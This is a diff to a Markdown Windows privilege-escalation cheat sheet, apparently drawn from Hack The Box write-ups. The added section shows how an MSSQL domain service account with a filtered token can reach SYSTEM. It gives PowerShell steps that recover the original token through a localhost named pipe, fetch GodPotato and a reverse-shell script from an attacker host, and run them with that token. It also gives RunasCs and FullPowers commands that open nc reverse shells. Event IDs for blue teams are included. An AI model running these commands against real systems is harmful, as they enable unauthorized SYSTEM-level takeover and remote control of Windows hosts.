@@ -988,13 +988,108 @@ whoami /priv              # SeImpersonatePrivilege is listed now
 
 From here you are in the normal SeImpersonate scenario: choose the Potato that fits the Windows version from the table above.
 
-⚠️ **Limits of this scenario:** FullPowers is made for `LOCAL SERVICE` and `NETWORK SERVICE` only. It does not help an ordinary user, because the task returns what the account is already entitled to and adds nothing to it. If the tool fails, first check whether the account can register a task at all.
+⚠️ **Limits of this scenario:** FullPowers is made for `LOCAL SERVICE` and `NETWORK SERVICE` only. If the service runs as a domain account such as `svc_sql`, go to the next scenario. It does not help an ordinary user, because the task returns what the account is already entitled to and adds nothing to it. If the tool fails, first check whether the account can register a task at all.
 
 🕵️ **OPSEC:** 🟡 if you do it by hand and delete the task, and 🔴 if you drop FullPowers and a Potato on disk, because they are well-known tools. Creating the task is logged as **4698** and deleting it as **4699** (if auditing of Other Object Access Events is on), plus **106** and **141** in `Microsoft-Windows-TaskScheduler/Operational`. For the blue team: a service account registering a task for itself, followed by a process running as SYSTEM, deserves an alert.
 
 > 🧪 **Worked example:** a flaw in the UPnP Device Host service (`upnphost`) gave us a shell as `nt authority\local service` → `whoami /priv` has only `SeChangeNotifyPrivilege` and `SeCreateGlobalPrivilege` → `FullPowers.exe -c "C:\Users\Public\nc64.exe <IP> <PORT> -e cmd" -z` → a new shell with `SeImpersonatePrivilege  Enabled` → `GodPotato-NET4.exe -cmd "cmd /c whoami"` → `nt authority\system`.
 
 🔗 **Sources:** [FullPowers (itm4n)](https://github.com/itm4n/FullPowers), [Give Me Back My Privileges! Please? (itm4n)](https://itm4n.github.io/localservice-privileges/), [HackTricks – Abusing Tokens](https://hacktricks.wiki/en/windows-hardening/windows-local-privilege-escalation/privilege-escalation-abusing-tokens.html)
+
+---
+
+## Scenario: MSSQL as a domain account with a Restricted Token → recover the token with a Named Pipe → GodPotato
+
+[![GitHub](https://img.shields.io/badge/GitHub-googleprojectzero%2FNtObjectManager-181717?logo=github)](https://github.com/googleprojectzero/sandbox-attacksurface-analysis-tools)
+[![GitHub](https://img.shields.io/badge/GitHub-BeichenDream%2FGodPotato-181717?logo=github)](https://github.com/BeichenDream/GodPotato)
+
+📌 **The situation:** You got a shell through `xp_cmdshell`, MSSQL runs as a **domain account** such as `<DOMAIN>\svc_sql`, and `whoami /priv` does not list SeImpersonatePrivilege. The service runs with a filtered token, as in the previous scenario, but FullPowers does not fit here because it is made only for the two built-in accounts.
+
+**Which one do I use?**
+
+| The account you have | SeImpersonate in `whoami /priv` | Method |
+|---|---|---|
+| Any service account | Listed (even if `Disabled`) | Straight to a Potato |
+| `LOCAL SERVICE` / `NETWORK SERVICE` | Missing | FullPowers or a scheduled task (previous scenario) |
+| A domain service account (such as `svc_sql`) | Missing | Recover the token with a named pipe (this scenario) |
+| A domain service account whose password you know | Missing | RunasCs with logon type 5 (end of this scenario) |
+
+📌 **Why it works:** When the service starts, Windows creates a logon session for the account, and **LSASS** keeps the first token made in it. That is the original token, before the filtering. When you open a named pipe through `\\localhost\pipe\...`, the connection goes over **SMB**, and the SMB client runs in the kernel and authenticates with the token saved for the session, not with your process's token. So when your pipe impersonates the client, you get the original token.
+
+```mermaid
+flowchart TD
+    A[Shell as svc_sql<br/>filtered token] --> B[Create a named pipe and wait]
+    B --> C["Open it from localhost over SMB"]
+    C --> D[The kernel uses the original token<br/>saved in LSASS]
+    D --> E[Impersonate the client<br/>= a token with SeImpersonate]
+    E --> F[Run GodPotato with that token]
+    F --> S[NT AUTHORITY\SYSTEM]
+```
+
+#### 1) Prepare the module on your machine and copy it over
+
+```powershell
+# on your machine, in pwsh
+Save-Module -Name NtObjectManager -Path .
+Compress-Archive -Path ./NtObjectManager/* -DestinationPath ./NtObjectManager.zip
+```
+
+```powershell
+# on the victim
+cd C:\ProgramData
+iwr http://<ATTACKER_IP>/NtObjectManager.zip -OutFile NtObjectManager.zip
+Expand-Archive NtObjectManager.zip -DestinationPath .
+cd .\<VERSION>            # a folder named after the version, 2.0.1 for example
+Import-Module .\NtObjectManager.psm1
+```
+
+#### 2) Get the original token
+
+```powershell
+$pipe = New-NtNamedPipeFile \\.\pipe\<PIPE_NAME> -Win32Path
+$job = Start-Job { $pipe.Listen() }
+
+# it must be localhost so the connection goes over SMB
+$file = Get-NtFile \\localhost\pipe\<PIPE_NAME> -Win32Path
+$token = Use-NtObject($pipe.Impersonate()) { Get-NtToken -Impersonation }
+
+# make sure SeImpersonatePrivilege is there
+$token.Privileges | ft Name, Attributes, DisplayName
+```
+
+📌 **Explanation:** `New-NtNamedPipeFile` creates the pipe, `Start-Job` makes it wait in the background so your shell does not hang, and `Get-NtFile` is the client that connects. `Impersonate()` impersonates the client, and `Get-NtToken -Impersonation` takes a copy of the token. If you connect with `\\.\pipe\` instead of `\\localhost\pipe\`, the connection does not go over SMB and you do not get the original token.
+
+#### 3) Test the token, then go to SYSTEM
+
+```powershell
+# the output does not show in your shell, so write it to a file
+New-Win32Process -CommandLine 'cmd.exe /c whoami /priv > C:\ProgramData\out.txt 2>&1' -Token $token
+type C:\ProgramData\out.txt
+
+# shell.ps1 = a PowerShell reverse shell
+iwr http://<ATTACKER_IP>/GodPotato-NET4.exe -OutFile C:\ProgramData\gp.exe
+iwr http://<ATTACKER_IP>/shell.ps1 -OutFile C:\ProgramData\shell.ps1
+New-Win32Process -CommandLine 'C:\ProgramData\gp.exe -cmd "powershell -ep bypass -File C:\ProgramData\shell.ps1"' -Token $token
+```
+
+📌 **Explanation:** `New-Win32Process -Token` starts a new process with the original token, while your first shell stays filtered. That is why GodPotato has to be started from here with `-Token`, not directly from the shell. The reverse shell reaches you as `nt authority\system`.
+
+#### Alternative: if you know the account's password
+
+```powershell
+.\RunasCs.exe <USER> <PASSWORD> "whoami /priv" --logon-type 5 --bypass-uac
+.\RunasCs.exe <USER> <PASSWORD> cmd.exe -r <IP>:<PORT> --logon-type 5 --bypass-uac
+```
+
+📌 **Explanation:** Logon type 5 is a **service logon**, so it creates a new logon session with a full token, without the service's filtering. The account needs the **Log on as a service** right (`SeServiceLogonRight`), which is normal for a service account. The tool: [RunasCs](https://github.com/antonioCoco/RunasCs).
+
+⚠️ **Limits of this scenario:** It only gives back what was in the original token. If the account never had SeImpersonate, you will not find it there. Check step 2 before you download GodPotato.
+
+🕵️ **OPSEC:** 🟡 for the token step alone, and 🔴 with `xp_cmdshell` and GodPotato. What shows up: `sqlservr.exe` starting `cmd.exe` or `powershell.exe` (**4688**), the module loading in ScriptBlock Logging (**4104**), and the pipe being created and connected to in Sysmon (**17** and **18**). For the blue team: the strongest signal is a child process of `sqlservr.exe` followed by a process running as SYSTEM.
+
+> 🧪 **Worked example (HTB DarkZero):** a shell as `svc_sql` from `xp_cmdshell` without SeImpersonate → `Import-Module .\NtObjectManager.psm1` → a named pipe and a connection from `\\localhost\pipe\` → the original token has `SeImpersonatePrivilege` → `New-Win32Process` runs GodPotato with that token → `nt authority\system`.
+
+🔗 **Sources:** the steps come from [HTB DarkZero (0xdf)](https://0xdf.gitlab.io/2026/04/04/htb-darkzero.html#shell-as-darkzero-extsvc_sql-on-dc02) and [HTB Signed (0xdf)](https://0xdf.gitlab.io/2026/02/07/htb-signed.html#via-seimpersonate-restoration), and the original idea from [Sharing a Logon Session a Little Too Much (Tyranid's Lair)](https://www.tiraniddo.dev/2020/04/sharing-logon-session-little-too-much.html)
 
 ---
 
